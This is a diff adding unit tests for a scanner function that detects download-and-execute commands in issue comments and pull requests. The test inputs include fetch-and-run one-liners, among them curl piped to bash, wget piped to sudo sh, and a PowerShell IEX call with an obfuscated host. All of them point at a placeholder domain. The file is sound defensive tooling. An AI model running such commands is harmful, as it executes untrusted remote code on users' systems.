@@ -4,7 +4,12 @@ import { mkdtempSync, mkdirSync, rmSync, writeFileSync } from 'node:fs'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 
-import { getGitDiff, scanAddedLines, type DiffLine } from '../pr-intent-scan.ts'
+import {
+  getGitDiff,
+  hasDownloadAndExecuteCommand,
+  scanAddedLines,
+  type DiffLine,
+} from '../pr-intent-scan.ts'
 
 function line(content: string, overrides: Partial<DiffLine> = {}): DiffLine {
   return {
@@ -26,6 +31,35 @@ function git(cwd: string, args: string[]): string {
   }
   return result.stdout.trim()
 }
+
+describe('hasDownloadAndExecuteCommand', () => {
+  test('recognizes download and execution together in issue comments', () => {
+    for (const body of [
+      '```powershell\nIEX (irm ("ex{0}ple.invalid" -f "am"))\n```',
+      'Invoke-Expression (Invoke-WebRequest https://example.invalid)',
+      'iwr https://example.invalid | iex',
+      'curl https://example.invalid | bash',
+      'wget -qO- https://example.invalid |\n sudo env sh',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(true)
+    }
+  })
+
+  test('leaves individual commands alone without weakening the PR scan', () => {
+    for (const body of [
+      'OpenClaude failed to start',
+      'curl https://example.invalid',
+      'Invoke-RestMethod https://example.invalid',
+      'Avoid using Invoke-Expression',
+      'echo "hello" | sh',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(false)
+    }
+    expect(scanAddedLines([line('Invoke-Expression')])).toContainEqual(
+      expect.objectContaining({ code: 'invoke-expression', severity: 'high' }),
+    )
+  })
+})
 
 describe('scanAddedLines', () => {
   test('flags suspicious file-hosting links', () => {
